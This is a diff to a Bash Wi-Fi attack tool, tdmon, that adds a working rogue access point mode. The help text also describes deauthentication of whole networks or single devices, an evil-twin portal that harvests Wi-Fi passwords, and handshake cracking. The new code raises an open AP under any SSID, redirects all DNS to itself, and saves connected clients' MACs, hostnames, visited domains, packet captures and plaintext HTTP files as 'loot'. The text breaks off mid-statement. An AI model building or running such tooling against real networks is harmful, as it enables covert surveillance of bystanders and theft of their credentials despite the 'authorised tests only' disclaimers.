@@ -68,7 +68,9 @@ ${BOLD}HOME MENU${RESET}
     1) Scan & attack             - the full live flow described below
     2) Crack an existing capture - offline: crack a .cap / .pcapng / .hc22000
                                    you already have (no adapter/radio needed)
-    3) Settings                  - defaults that persist between runs
+    3) Rogue AP                  - broadcast any SSID you choose as an open
+                                   network and collect client/DHCP/DNS data
+    4) Settings                  - defaults that persist between runs
                                    (~/.config/tdmon/): default wordlist, banner,
                                    deauth style, capture timeout, success bell,
                                    loot folders, explain mode, and your own
@@ -99,6 +101,11 @@ ${BOLD}WHAT IT DOES (Scan & attack, step by step)${RESET}
                             (TP-Link/Jio/Airtel/BSNL/Huawei/ZTE) and opens at
                             that brand's login host, then falls back to TP-Link.
                             Needs dnsmasq + python3. For authorised tests only.
+       5) Rogue AP        - broadcast any SSID you choose as a pure open AP
+                            (no cloning, no deauth) and collect connected
+                            clients, DHCP leases/hostnames, DNS/TLS-SNI domains,
+                            optional pcap, and plaintext HTTP objects. Needs
+                            airbase-ng + dnsmasq. For authorised tests only.
   5. ${BOLD}Deauth target${RESET} - you choose who gets kicked:
        - Blanket: broadcast deauth to the whole network (all devices).
        - Specific device: tdmon scans for connected clients, lists them,
@@ -115,17 +122,25 @@ ${BOLD}WHAT IT DOES (Scan & attack, step by step)${RESET}
        2) run hashcat here now (mode 22000).
 
 ${BOLD}FILES IT WRITES (in /root/)${RESET}
+  (default output is /root/; with Loot folders enabled, capture files go to
+   /root/tdmon-loot/<net>_<bssid>/ and Rogue AP sessions always go to
+   /root/tdmon-loot/rogue-ap_<ssid>_<time>/ as a structured folder.)
   handshake_<net>_<time>.cap        raw captured handshake
   tdmon_<net>_<time>.hc22000        hashcat-ready file (export it anywhere)
   tdmon_hashcat_<net>.txt           hashcat result, if cracked locally
   evil_twin_<net>_<time>.tsv        verified password(s) harvested by the twin
   evil_twin_wrong_<net>_<time>.tsv  rejected wrong guesses (when verification is on)
+  rogue-ap_<ssid>_<time>/           structured Rogue AP loot packet: README.txt,
+                                    clients.tsv, domains-visited.tsv, events.log,
+                                    capture.pcap, optional http-objects/, logs/
   (when a capture succeeds you can type your own name for it;
    press ENTER to keep the automatic name shown above.)
 
 ${BOLD}REQUIREMENTS${RESET}
   Root, a monitor-mode capable adapter, and the aircrack-ng suite.
   Evil twin: dnsmasq and python3 (the rest is in the aircrack-ng suite).
+  Rogue AP: dnsmasq (airbase-ng comes with aircrack-ng); tcpdump or tshark
+            optional for capture.pcap and domain/HTTP extraction.
   Optional for the GPU route: hashcat and hcxtools (hcxpcapngtool).
 
 ${BOLD}DISCLAIMER${RESET}
@@ -165,6 +180,11 @@ ET_AP_PID=""; ET_DNS_PID=""; ET_WEB_PID=""; ET_DEAUTH_PID=""
 ET_IFACE=""; ET_CREDS=""; ET_WRONG=""; ET_STOPFLAG=""
 ET_VERIFY_HC=""; ET_VERIFY_CAP=""
 ET_AP_ADDR="192.168.66.1"
+
+# Rogue AP runtime state
+ROGUE_IFACE=""; ROGUE_AP_PID=""; ROGUE_DNS_PID=""; ROGUE_CAP_PID=""
+ROGUE_STAGE=""; ROGUE_STOP=0
+ROGUE_AP_ADDR="192.168.66.1"
 
 # ----------------------------------------------------------------------------
 # Persistent settings  (~/.config/tdmon/)
@@ -490,6 +510,10 @@ cleanup() {
   [[ -n "$ET_DNS_PID"    ]] && kill "$ET_DNS_PID"    2>/dev/null
   [[ -n "$ET_AP_PID"     ]] && kill "$ET_AP_PID"     2>/dev/null
   [[ -n "${ET_IFACE:-}"  ]] && ip link delete "$ET_IFACE" >/dev/null 2>&1
+  [[ -n "$ROGUE_CAP_PID" ]] && kill "$ROGUE_CAP_PID" 2>/dev/null
+  [[ -n "$ROGUE_DNS_PID" ]] && kill "$ROGUE_DNS_PID" 2>/dev/null
+  [[ -n "$ROGUE_AP_PID"  ]] && kill "$ROGUE_AP_PID"  2>/dev/null
+  [[ -n "${ROGUE_IFACE:-}" ]] && ip link delete "$ROGUE_IFACE" >/dev/null 2>&1
   [[ -n "$CAP_PID"  ]] && kill "$CAP_PID"  2>/dev/null
   [[ -n "$SCAN_PID" ]] && kill "$SCAN_PID" 2>/dev/null
   wait 2>/dev/null
@@ -1283,7 +1307,8 @@ et_find_verify_hc() {
     fi
   fi
   if [[ ! -s "$dst" ]]; then
-    for f in "$(loot_dir)"/*.hc22000 /root/*.hc22000 /root/tdmon-loot/*/*.hc22000; do
+    local out_base="${TDMON_OUT_BASE:-/root}" loot_base="${TDMON_LOOT_BASE:-/root/tdmon-loot}"
+    for f in "$(loot_dir)"/*.hc22000 "$out_base"/*.hc22000 "$loot_base"/*/*.hc22000; do
       [[ -s "$f" ]] || continue
       grep -iE "^WPA\*0[12]\*[^*]*\*${mac}\*" "$f" >> "$dst" 2>/dev/null || true
       [[ -s "$dst" ]] && break
@@ -1857,6 +1882,619 @@ BOX
 }
 
 # ----------------------------------------------------------------------------
+# MODE 5 : pure rogue AP (open AP, arbitrary SSID, structured loot)
+# ----------------------------------------------------------------------------
+rogue_ssid_slug() {
+  local s="${1:-}"
+  s="${s//[^A-Za-z0-9_-]/_}"
+  s="${s:0:40}"
+  [[ -z "$s" ]] && s="hidden"
+  printf '%s' "$s"
+}
+
+rogue_os_guess() {
+  local s="${1:-}"
+  s="${s,,}"
+  case "$s" in
+    ""|\*) printf '' ;;
+    *iphone*|*ipad*|*ipod*|*macbook*|*imac*|*apple*|*mac-*) printf 'iOS/macOS' ;;
+    *desktop-*|*laptop-*|*windows*|*win-*) printf 'Windows' ;;
+    *galaxy*|*sm-*|*pixel*|*oneplus*|*redmi*|*android*) printf 'Android' ;;
+    *) printf '' ;;
+  esac
+}
+
+# $1 = loot base, $2 = ssid, $3 = timestamp -> unique session folder path
+rogue_loot_dest() {
+  local base="$1" slug ts d n=2
+  slug="$(rogue_ssid_slug "$2")"
+  ts="${3:-$(date +%Y%m%d_%H%M%S)}"
+  d="$base/rogue-ap_${slug}_${ts}"
+  while [[ -e "$d" ]]; do
+    d="$base/rogue-ap_${slug}_${ts}-$n"
+    n=$((n+1))
+  done
+  printf '%s' "$d"
+}
+
+# Count currently associated clients (airbase log state) plus DHCP leases.
+rogue_live_clients() {
+  local leases="${1:-}" airlog="${2:-}"
+  {
+    [[ -n "$leases" && -f "$leases" ]] && awk 'NF>=3 { print tolower($2) }' "$leases"
+    [[ -n "$airlog" && -f "$airlog" ]] && awk '
+      {
+        mac=""
+        if (match($0, /([0-9A-Fa-f][0-9A-Fa-f]:){5}[0-9A-Fa-f][0-9A-Fa-f]/))
+          mac=tolower(substr($0, RSTART, RLENGTH))
+        if (mac=="") next
+        low=tolower($0)
+        if (low ~ /disassociated/) st[mac]=0
+        else if (low ~ /associated/) st[mac]=1
+      }
+      END { for (m in st) if (st[m]) print m }
+    ' "$airlog"
+  } | awk 'NF { seen[tolower($0)]=1 } END { n=0; for (m in seen) n++; print n }'
+}
+
+rogue_write_clients() {
+  local airlog="${1:-}" leases="${2:-}" out="$3"
+  local ev="$WORK/rogue_clients_ev.$$" le="$WORK/rogue_clients_leases.$$"
+  : > "$ev"; : > "$le"
+  if [[ -n "$airlog" && -f "$airlog" ]]; then
+    awk '
+      function ts_of(line) {
+        if (match(line, /^[0-9][0-9]\/[0-9][0-9]\/[0-9][0-9][0-9][0-9] [0-9][0-9]:[0-9][0-9]:[0-9][0-9]/))
+          return substr(line, RSTART, RLENGTH)
+        if (match(line, /^[0-9][0-9]:[0-9][0-9]:[0-9][0-9]/))
+          return substr(line, RSTART, RLENGTH)
+        return "-"
+      }
+      {
+        low=tolower($0)
+        if (low !~ /associated/) next
+        mac=""
+        if (match($0, /([0-9A-Fa-f][0-9A-Fa-f]:){5}[0-9A-Fa-f][0-9A-Fa-f]/))
+          mac=tolower(substr($0, RSTART, RLENGTH))
+        if (mac=="") next
+        act = (low ~ /disassociated/) ? "disassoc" : "assoc"
+        print mac "\t" ts_of($0) "\t" act
+      }
+    ' "$airlog" >> "$ev"
+  fi
+  if [[ -n "$leases" && -f "$leases" ]]; then
+    awk 'NF>=3 { h=$4; if (h=="*") h=""; print tolower($2) "\t" $3 "\t" h }' "$leases" >> "$le"
+  fi
+  [[ -s "$le" ]] || printf '__none__\t\t\n' >> "$le"
+  {
+    printf 'mac\tvendor\tip\thostname\tos_guess\tfirst_seen\tlast_seen\tstatus\n'
+    awk -F'\t' -v OFS='\t' '
+      FNR==NR { if ($1 != "__none__") { ip[$1]=$2; host[$1]=$3; order[$1]=1 } next }
+      {
+        m=$1; order[m]=1
+        if ($2 != "" && !(m in first)) first[m]=$2
+        if ($2 != "") last[m]=$2
+        if ($3=="assoc") st[m]="associated"
+        else if ($3=="disassoc") st[m]="disassociated"
+      }
+      END {
+        for (m in order) {
+          stt = (m in st) ? st[m] : ((m in ip) ? "dhcp-only" : "seen")
+          printf "%s\t%s\t%s\t%s\t%s\t%s\n", m, ip[m], host[m], first[m], last[m], stt
+        }
+      }
+    ' "$le" "$ev" \
+    | while IFS=$'\t' read -r mac ip host first last status; do
+        local vendor os
+        vendor="$(oui_vendor "$mac" 2>/dev/null || true)"
+        os="$(rogue_os_guess "$host")"
+        printf '%s\t%s\t%s\t%s\t%s\t%s\t%s\t%s\n' \
+          "$mac" "${vendor:--}" "${ip:--}" "${host:--}" "${os:--}" \
+          "${first:--}" "${last:--}" "${status:--}"
+      done
+  } > "$out"
+  rm -f "$ev" "$le"
+}
+
+rogue_write_events() {
+  local airlog="${1:-}" dnslog="${2:-}" out="$3" year body
+  year="$(date +%Y)"
+  body="$WORK/rogue_events_body.$$"
+  : > "$body"
+  {
+    if [[ -n "$airlog" && -f "$airlog" ]]; then
+      awk -v OFS='\t' -v year="$year" '
+        function mon(m,   i, mm) {
+          split("Jan Feb Mar Apr May Jun Jul Aug Sep Oct Nov Dec", mm, " ")
+          for (i=1;i<=12;i++) if (mm[i]==m) return sprintf("%02d", i)
+          return "01"
+        }
+        function norm(line,   s, a) {
+          if (match(line, /^[0-9][0-9]\/[0-9][0-9]\/[0-9][0-9][0-9][0-9] [0-9][0-9]:[0-9][0-9]:[0-9][0-9]/)) {
+            s=substr(line, RSTART, RLENGTH)
+            return substr(s,7,4) "-" substr(s,4,2) "-" substr(s,1,2) " " substr(s,12,8)
+          }
+          if (match(line, /^[A-Z][a-z][a-z] +[0-9]+ [0-9][0-9]:[0-9][0-9]:[0-9][0-9]/)) {
+            s=substr(line, RSTART, RLENGTH); split(s, a, " ")
+            return year "-" mon(a[1]) "-" sprintf("%02d", a[2]) " " a[3]
+          }
+          if (match(line, /[0-9][0-9]:[0-9][0-9]:[0-9][0-9]/))
+            return substr(line, RSTART, RLENGTH)
+          return "-"
+        }
+        {
+          low=tolower($0)
+          if (low !~ /associated/) next
+          mac=""
+          if (match($0, /([0-9A-Fa-f][0-9A-Fa-f]:){5}[0-9A-Fa-f][0-9A-Fa-f]/))
+            mac=tolower(substr($0, RSTART, RLENGTH))
+          if (mac=="") next
+          ev = (low ~ /disassociated/) ? "disassociate" : "associate"
+          printf "%s\t%s\t%s\t\t\n", norm($0), ev, mac
+        }
+      ' "$airlog"
+    fi
+    if [[ -n "$dnslog" && -f "$dnslog" ]]; then
+      awk -v OFS='\t' -v year="$year" '
+        function mon(m,   i, mm) {
+          split("Jan Feb Mar Apr May Jun Jul Aug Sep Oct Nov Dec", mm, " ")
+          for (i=1;i<=12;i++) if (mm[i]==m) return sprintf("%02d", i)
+          return "01"
+        }
+        function norm(line,   s, a) {
+          if (match(line, /^[A-Z][a-z][a-z] +[0-9]+ [0-9][0-9]:[0-9][0-9]:[0-9][0-9]/)) {
+            s=substr(line, RSTART, RLENGTH); split(s, a, " ")
+            return year "-" mon(a[1]) "-" sprintf("%02d", a[2]) " " a[3]
+          }
+          return "-"
+        }
+        /DHCPACK/ {
+          ts=norm($0)
+          rest=$0; sub(/.*DHCPACK[^)]*\) /,"",rest)
+          split(rest, a, " ")
+          ip=a[1]; mac=tolower(a[2]); host=a[3]
+          if (host ~ /^[0-9A-Fa-f][0-9A-Fa-f]:/) host=""
+          printf "%s\t%s\t%s\t%s\t%s\n", ts, "dhcp-ack", mac, ip, host
+        }
+      ' "$dnslog"
+    fi
+  } > "$body"
+  {
+    printf 'timestamp\tevent\tmac\tip\thostname\n'
+    [[ -s "$body" ]] && sort -t$'\t' -k1,1 "$body"
+  } > "$out"
+  rm -f "$body"
+}
+
+rogue_write_domains() {
+  local dnslog="${1:-}" leases="${2:-}" pcap="${3:-}" out="$4"
+  local raw="$WORK/rogue_dom_raw.$$" ipmap="$WORK/rogue_ipmap.$$" body="$WORK/rogue_dom_body.$$"
+  : > "$raw"; : > "$ipmap"; : > "$body"
+  if [[ -n "$leases" && -f "$leases" ]]; then
+    awk 'NF>=3 { print $3 "\t" tolower($2) }' "$leases" > "$ipmap"
+  fi
+  [[ -s "$ipmap" ]] || printf '__none__\t\n' > "$ipmap"
+  if [[ -n "$dnslog" && -f "$dnslog" ]]; then
+    awk -v year="$(date +%Y)" '
+      function mon(m,   i, mm) {
+        split("Jan Feb Mar Apr May Jun Jul Aug Sep Oct Nov Dec", mm, " ")
+        for (i=1;i<=12;i++) if (mm[i]==m) return sprintf("%02d", i)
+        return "01"
+      }
+      function ts_of(line,   s, a) {
+        if (match(line, /^[A-Z][a-z][a-z] +[0-9]+ [0-9][0-9]:[0-9][0-9]:[0-9][0-9]/)) {
+          s=substr(line, RSTART, RLENGTH); split(s, a, " ")
+          return year "-" mon(a[1]) "-" sprintf("%02d", a[2]) " " a[3]
+        }
+        return "-"
+      }
+      /query\[/ {
+        ts=ts_of($0); line=$0
+        if (!match(line, /query\[[^]]*\] /)) next
+        rest=substr(line, RSTART+RLENGTH)
+        dom=rest; sub(/ .*/, "", dom)
+        ip=""
+        if (match(line, / from [0-9.]+/)) ip=substr(line, RSTART+6, RLENGTH-6)
+        if (dom != "" && ip != "") print ts "\t" ip "\t" tolower(dom) "\t" "dns"
+      }
+    ' "$dnslog" >> "$raw"
+  fi
+  if [[ -s "$pcap" ]] && command -v tshark >/dev/null 2>&1; then
+    tshark -r "$pcap" -Y "tls.handshake.extensions_server_name || http.request" -T fields \
+      -e frame.time_epoch -e ip.src -e tls.handshake.extensions_server_name \
+      -e http.request.full_uri -e http.host 2>/dev/null \
+    | awk -F'\t' -v OFS='\t' '
+      function host_of(uri) {
+        sub(/^[a-zA-Z]+:\/\//,"",uri)
+        sub(/[\/:].*/,"",uri)
+        return uri
+      }
+      {
+        ts = (strftime("%Y-%m-%d %H:%M:%S", int($1)) != "") ? strftime("%Y-%m-%d %H:%M:%S", int($1)) : $1
+        ip=$2; sni=$3; uri=$4; hdr=$5
+        if (sni != "") {
+          split(sni, s1, ","); dom=tolower(s1[1])
+          if (dom != "") print ts "\t" ip "\t" dom "\t" "sni"
+        }
+        if (hdr != "") {
+          split(hdr, s2, ","); dom=tolower(s2[1]); sub(/:.*/,"",dom)
+          if (dom != "") print ts "\t" ip "\t" dom "\t" "http"
+        } else if (uri != "") {
+          split(uri, s3, ","); dom=tolower(host_of(s3[1]))
+          if (dom != "") print ts "\t" ip "\t" dom "\t" "http"
+        }
+      }
+    ' >> "$raw"
+  fi
+  if [[ -s "$raw" ]]; then
+    awk -F'\t' -v OFS='\t' '
+      NR==FNR { if ($1 != "__none__") map[$1]=$2; next }
+      {
+        ts=$1; ip=$2; dom=$3; src=$4
+        mac = (ip in map) ? map[ip] : ""
+        key = mac SUBSEP ip SUBSEP dom
+        if (!(key in first)) { first[key]=ts; order[++n]=key }
+        if (last[key] == "" || ts > last[key]) last[key]=ts
+        if (ts < first[key] || first[key] == "-") first[key]=ts
+        hits[key]++
+        if (index(srcs[key], src) == 0) srcs[key] = (srcs[key]=="" ? src : srcs[key] "," src)
+        cmac[key]=mac; cip[key]=ip; cdom[key]=dom
+      }
+      END {
+        for (i=1;i<=n;i++) {
+          k=order[i]
+          printf "%s\t%s\t%s\t%s\t%s\t%s\t%d\n", \
+            (cmac[k]==""?"-":cmac[k]), cip[k], cdom[k], srcs[k], first[k], last[k], hits[k]
+        }
+      }
+    ' "$ipmap" "$raw" > "$body"
+  fi
+  {
+    printf 'client_mac\tclient_ip\tdomain\tsource\tfirst_seen\tlast_seen\thits\n'
+    [[ -s "$body" ]] && sort -t$'\t' -k5,5 -k3,3 "$body"
+  } > "$out"
+  rm -f "$raw" "$ipmap" "$body"
+}
+
+rogue_write_readme() {
+  local out="$1" ssid="$2" ch="$3" iface="$4" start="$5" end="$6"
+  local ncl="$7" ndom="$8" pcap="$9" http="${10}"
+  local sd ed dur
+  sd="$(date -d "@$start" '+%Y-%m-%d %H:%M:%S' 2>/dev/null || printf '%s' "$start")"
+  ed="$(date -d "@$end" '+%Y-%m-%d %H:%M:%S' 2>/dev/null || printf '%s' "$end")"
+  dur=$(( ${end:-0} - ${start:-0} )); (( dur < 0 )) && dur=0
+  local pcap_txt="not captured"
+  [[ "$pcap" == 1 ]] && pcap_txt="capture.pcap"
+  local http_txt="none (no plaintext HTTP objects recovered)"
+  [[ "$http" == 1 ]] && http_txt="http-objects/ (plaintext HTTP files only)"
+  cat > "$out" <<EOF
+tdmon — Rogue AP session
+=========================
+SSID       : $ssid
+Channel    : $ch
+Interface  : $iface
+Started    : $sd
+Ended      : $ed
+Duration   : ${dur}s
+Network    : open (no passphrase)
+Clients    : $ncl
+Domains    : $ndom
+Packet cap : $pcap_txt
+HTTP files : $http_txt
+
+Files in this folder
+--------------------
+README.txt           This summary and column guide.
+clients.tsv          One row per client seen via 802.11 association or DHCP.
+                     Columns: mac, vendor, ip, hostname, os_guess (hostname
+                     heuristic), first_seen, last_seen, status.
+domains-visited.tsv  Domains looked up by clients (DNS) and, when present in
+                     the pcap, TLS SNI / plaintext HTTP Host. Deduplicated per
+                     client and domain.
+                     Columns: client_mac, client_ip, domain, source
+                     (dns, sni, http; comma-separated if multiple),
+                     first_seen, last_seen, hits.
+events.log           Timeline of association events and DHCP ACKs.
+                     Columns: timestamp, event, mac, ip, hostname.
+capture.pcap         Raw packets captured on the AP tap interface (optional).
+http-objects/        Files recovered from plaintext HTTP in the pcap (only
+                     present when such traffic existed).
+logs/airbase.log     Raw airbase-ng output (association events, probes).
+logs/dnsmasq.log     Raw dnsmasq DHCP and DNS query log.
+
+What this can and cannot show
+-----------------------------
+- DNS queries, TLS SNI / destination domains, DHCP hostnames and client MACs
+  are visible on an open rogue AP.
+- HTTPS/TLS page content, photos, URLs paths and passwords are NOT recoverable
+  from a pure rogue AP; payloads are encrypted end-to-end.
+- Plaintext HTTP traffic (rare today) may be recovered under http-objects/.
+- This folder contains sensitive client telemetry from an authorised test.
+EOF
+}
+
+# Finalize staging dir into a structured loot folder. Echoes final path.
+rogue_finalize() {
+  local stage="$1" ssid="$2" ch="$3" iface="$4" start="$5" end="$6"
+  local base="${TDMON_LOOT_BASE:-/root/tdmon-loot}"
+  local ts slug dest tmp ncl ndom pcap_flag=0 http_flag=0
+  mkdir -p "$base" || return 1
+  ts="$(date -d "@$end" '+%Y%m%d_%H%M%S' 2>/dev/null || date '+%Y%m%d_%H%M%S')"
+  dest="$(rogue_loot_dest "$base" "$ssid" "$ts")"
+  tmp="$base/.rogue-ap_tmp.$$.$RANDOM"
+  rm -rf "$tmp" 2>/dev/null
+  mkdir -p "$tmp/logs" || return 1
+  chmod 700 "$tmp" "$tmp/logs" 2>/dev/null
+
+  rogue_write_clients "$stage/logs/airbase.log" "$stage/leases" "$tmp/clients.tsv"
+  rogue_write_domains "$stage/logs/dnsmasq.log" "$stage/leases" "$stage/capture.pcap" "$tmp/domains-visited.tsv"
+  rogue_write_events "$stage/logs/airbase.log" "$stage/logs/dnsmasq.log" "$tmp/events.log"
+
+  [[ -f "$stage/logs/airbase.log" ]] && cp "$stage/logs/airbase.log" "$tmp/logs/airbase.log" 2>/dev/null
+  [[ -f "$stage/logs/dnsmasq.log" ]] && cp "$stage/logs/dnsmasq.log" "$tmp/logs/dnsmasq.log" 2>/dev/null
+
+  if [[ -s "$stage/capture.pcap" ]]; then
+    cp "$stage/capture.pcap" "$tmp/capture.pcap" 2>/dev/null && pcap_flag=1
+    if [[ "$pcap_flag" == 1 ]] && command -v tshark >/dev/null 2>&1; then
+      mkdir -p "$tmp/http-objects"
+      tshark -r "$tmp/capture.pcap" --export-objects http,"$tmp/http-objects" -q >/dev/null 2>&1 || true
+      if find "$tmp/http-objects" -type f 2>/dev/null | grep -q .; then
+        http_flag=1
+      else
+        rmdir "$tmp/http-objects" 2>/dev/null || rm -rf "$tmp/http-objects"
+      fi
+    fi
+  fi
+
+  ncl="$(awk 'NR>1{n++} END{print n+0}' "$tmp/clients.tsv" 2>/dev/null)"
+  ndom="$(awk 'NR>1{n++} END{print n+0}' "$tmp/domains-visited.tsv" 2>/dev/null)"
+  rogue_write_readme "$tmp/README.txt" "$ssid" "$ch" "$iface" "$start" "$end" \
+    "${ncl:-0}" "${ndom:-0}" "$pcap_flag" "$http_flag"
+
+  find "$tmp" -type d -exec chmod 700 {} + 2>/dev/null
+  find "$tmp" -type f -exec chmod 600 {} + 2>/dev/null
+  if ! mv "$tmp" "$dest" 2>/dev/null; then
+    rm -rf "$tmp" 2>/dev/null
+    return 1
+  fi
+  printf '%s' "$dest"
+}
+
+rogue_teardown() {
+  [[ -n "$ROGUE_CAP_PID" ]] && { kill "$ROGUE_CAP_PID" 2>/dev/null; ROGUE_CAP_PID=""; }
+  [[ -n "$ROGUE_DNS_PID" ]] && { kill "$ROGUE_DNS_PID" 2>/dev/null; ROGUE_DNS_PID=""; }
+  [[ -n "$ROGUE_AP_PID"  ]] && { kill "$ROGUE_AP_PID"  2>/dev/null; ROGUE_AP_PID=""; }
+  sleep 1
+  [[ -n "$ROGUE_IFACE" ]] && ip link delete "$ROGUE_IFACE" >/dev/null 2>&1
+  ROGUE_IFACE=""
+}
+
+do_rogue_ap() {
+  local pref_ssid="${1:-}" pref_ch="${2:-}"
+  [[ "$pref_ssid" == "<hidden>" ]] && pref_ssid=""
+  if [[ ! "$pref_ch" =~ ^[0-9]+$ ]] || (( pref_ch < 1 || pref_ch > 196 )); then pref_ch=""; fi
+  logo
+  printf '%s' "$RED$BOLD"
+  cat <<'BOX'
+   ╔══════════════════════════════════════════════════════════════════╗
+   ║   ROGUE AP — broadcast any name, watch who connects              ║
+   ╚══════════════════════════════════════════════════════════════════╝
+BOX
+  printf '%s' "$RESET"
+  say "  ${GREY}A pure open AP: no cloning, no deauth, no portal. Choose any SSID${RESET}"
+  say "  ${GREY}and tdmon collects clients, DHCP hostnames, DNS/TLS-SNI domains${RESET}"
+  say "  ${GREY}and optional pcap into a structured loot folder.${RESET}"
+  say "  ${GREY}Only raise it for networks/devices you own or are authorised to test.${RESET}"
+  echo
+
+  # --- prerequisites (before touching the radio) ----------------------------
+  local miss="" t
+  for t in airbase-ng dnsmasq; do
+    command -v "$t" >/dev/null 2>&1 || miss+="$t "
+  done
+  if [[ -n "$miss" ]]; then
+    warn "Missing for the rogue AP: $miss"
+    [[ " $miss " == *" airbase-ng "* ]] && offer_install "aircrack-ng" "the aircrack-ng suite" || true
+    [[ " $miss " == *" dnsmasq "*    ]] && offer_install "dnsmasq" "dnsmasq" || true
+    for t in airbase-ng dnsmasq; do
+      command -v "$t" >/dev/null 2>&1 || { err "$t is still missing — can't raise the rogue AP."; sleep 2; return; }
+    done
+  fi
+
+  if (( RADIO_READY == 0 )); then
+    setup_radio || { err "Rogue AP needs monitor mode/radio setup — aborting."; sleep 1; return; }
+  fi
+
+  local ssid="" ch=""
+  while true; do
+    if [[ -n "$pref_ssid" ]]; then
+      printf '  SSID to broadcast [%s]: ' "$pref_ssid"
+    else
+      printf '  SSID to broadcast: '
+    fi
+    read -r ssid || return
+    [[ -z "$ssid" && -n "$pref_ssid" ]] && ssid="$pref_ssid"
+    [[ -n "$ssid" ]] || { warn "SSID cannot be empty."; continue; }
+    if (( $(printf '%s' "$ssid" | wc -c) > 32 )); then
+      warn "SSID must be at most 32 bytes."; continue
+    fi
+    break
+  done
+  while true; do
+    printf '  Channel%s: ' "${pref_ch:+ [$pref_ch]}"
+    read -r ch || return
+    [[ -z "$ch" ]] && ch="${pref_ch:-6}"
+    if [[ "$ch" =~ ^[0-9]+$ ]] && (( ch >= 1 && ch <= 196 )); then break; fi
+    warn "Enter a channel from 1 to 196 (e.g. 1, 6, 11, 36)."
+  done
+
+  local want_pcap=0 ans=""
+  if command -v tcpdump >/dev/null 2>&1 || command -v tshark >/dev/null 2>&1; then
+    printf '  Capture raw traffic to capture.pcap? [Y/n]: '
+    read -r ans || ans=""
+    [[ "$ans" =~ ^[Nn] ]] || want_pcap=1
+  else
+    warn "Neither tcpdump nor tshark installed — capture.pcap disabled."
+  fi
+
+  echo
+  printf '  Type %sYES%s to raise the rogue AP "%s" on channel %s: ' "$BOLD" "$RESET" "$ssid" "$ch"
+  local c=""; read -r c || return
+  [[ "$c" == YES ]] || { warn "Wise choice. Back to the menu."; sleep 1; return; }
+
+  ROGUE_STOP=0
+  ROGUE_STAGE="$WORK/rogue"
+  rm -rf "$ROGUE_STAGE" 2>/dev/null
+  mkdir -p "$ROGUE_STAGE/logs"
+  local airlog="$ROGUE_STAGE/logs/airbase.log" dnslog="$ROGUE_STAGE/logs/dnsmasq.log"
+  local leases="$ROGUE_STAGE/leases" pcap="$ROGUE_STAGE/capture.pcap"
+  : > "$airlog"; : > "$dnslog"; : > "$leases"
+
+  # --- fake AP ---------------------------------------------------------------
+  iw dev "$MON" set channel "$ch" 2>/dev/null
+  ip link show at0 >/dev/null 2>&1 && ip link delete at0 >/dev/null 2>&1
+  info "Raising rogue AP '$ssid' on channel $ch (monitor iface $MON)"
+  local -a AB=(airbase-ng)
+  command -v stdbuf >/dev/null 2>&1 && AB=(stdbuf -oL airbase-ng)
+  "${AB[@]}" -e "$ssid" -c "$ch" -P "$MON" </dev/null >"$airlog" 2>&1 &
+  ROGUE_AP_PID=$!
+  sleep 4
+  if ! kill -0 "$ROGUE_AP_PID" 2>/dev/null; then
+    err "airbase-ng died before the rogue AP came up. Last words:"
+    printf '%s' "$DIM"; tail -n 8 "$airlog" | sed 's/^/      /'; printf '%s\n' "$RESET"
+    ROGUE_AP_PID=""
+    sleep 2; return
+  fi
+  ROGUE_IFACE="$(ip -o link show 2>/dev/null | awk -F': ' '$2 ~ /^at[0-9]+$/ {print $2; exit}')"
+  [[ -z "$ROGUE_IFACE" ]] && ROGUE_IFACE="$(grep -oE 'at[0-9]+' "$airlog" | head -n1)"
+  [[ -z "$ROGUE_IFACE" ]] && ROGUE_IFACE="at0"
+  if ! ip link show "$ROGUE_IFACE" >/dev/null 2>&1; then
+    err "The tap interface ($ROGUE_IFACE) never appeared — this driver may not do soft-AP in monitor mode."
+    printf '%s' "$DIM"; tail -n 8 "$airlog" | sed 's/^/      /'; printf '%s\n' "$RESET"
+    rogue_teardown; sleep 2; return
+  fi
+  ip link set "$ROGUE_IFACE" up 2>/dev/null
+  ip addr flush dev "$ROGUE_IFACE" 2>/dev/null
+  ip addr add "$ROGUE_AP_ADDR/24" dev "$ROGUE_IFACE" 2>/dev/null
+
+  # --- DHCP + DNS logging ----------------------------------------------------
+  cat > "$ROGUE_STAGE/dnsmasq.conf" <<EOF
+interface=$ROGUE_IFACE
+bind-dynamic
+dhcp-range=192.168.66.10,192.168.66.200,255.255.255.0,12h
+dhcp-option=3,$ROGUE_AP_ADDR
+dhcp-option=6,$ROGUE_AP_ADDR
+dhcp-leasefile=$leases
+address=/#/$ROGUE_AP_ADDR
+no-resolv
+no-hosts
+user=root
+log-queries
+log-dhcp
+pid-file=$ROGUE_STAGE/dnsmasq.pid
+EOF
+  dnsmasq -C "$ROGUE_STAGE/dnsmasq.conf" -k --log-facility="$dnslog" \
+          </dev/null >/dev/null 2>&1 &
+  ROGUE_DNS_PID=$!
+  sleep 1
+  if ! kill -0 "$ROGUE_DNS_PID" 2>/dev/null; then
+    err "dnsmasq wouldn't start (is something else already on port 53?)."
+    printf '%s' "$DIM"; tail -n 8 "$dnslog" 2>/dev/null | sed 's/^/      /'; printf '%s\n' "$RESET"
+    rogue_teardown; sleep 2; return
+  fi
+
+  # --- optional packet capture on the tap interface --------------------------
+  if (( want_pcap )); then
+    if command -v tcpdump >/dev/null 2>&1; then
+      tcpdump -i "$ROGUE_IFACE" -U -n -s 0 -w "$pcap" </dev/null \
+        >/dev/null 2>"$ROGUE_STAGE/logs/pcap.log" &
+      ROGUE_CAP_PID=$!
+    elif command -v tshark >/dev/null 2>&1; then
+      tshark -i "$ROGUE_IFACE" -F pcap -w "$pcap" -q </dev/null \
+        >/dev/null 2>>"$ROGUE_STAGE/logs/pcap.log" &
+      ROGUE_CAP_PID=$!
+    fi
+    sleep 1
+    if [[ -n "$ROGUE_CAP_PID" ]] && ! kill -0 "$ROGUE_CAP_PID" 2>/dev/null; then
+      warn "Packet capture tool exited early — continuing without capture.pcap."
+      ROGUE_CAP_PID=""
+    fi
+  fi
+
+  local start; start=$(date +%s)
+  trap 'ROGUE_STOP=1' INT
+  local got_clients=0
+  while (( ROGUE_STOP == 0 )); do
+    local cl dns_now pcap_sz now up
+    cl="$(rogue_live_clients "$leases" "$airlog")"
+    dns_now="$(grep -c 'query\[' "$dnslog" 2>/dev/null || true)"
+    [[ "$dns_now" =~ ^[0-9]+$ ]] || dns_now=0
+    pcap_sz=0; [[ -s "$pcap" ]] && pcap_sz="$(stat -c%s "$pcap" 2>/dev/null || echo 0)"
+    now=$(date +%s); up=$(( now - start ))
+
+    logo
+    ok "ROGUE AP LIVE  —  $ssid"
+    printf '      AP       : %s%s%s   channel %s   iface %s   %s(open network)%s\n' \
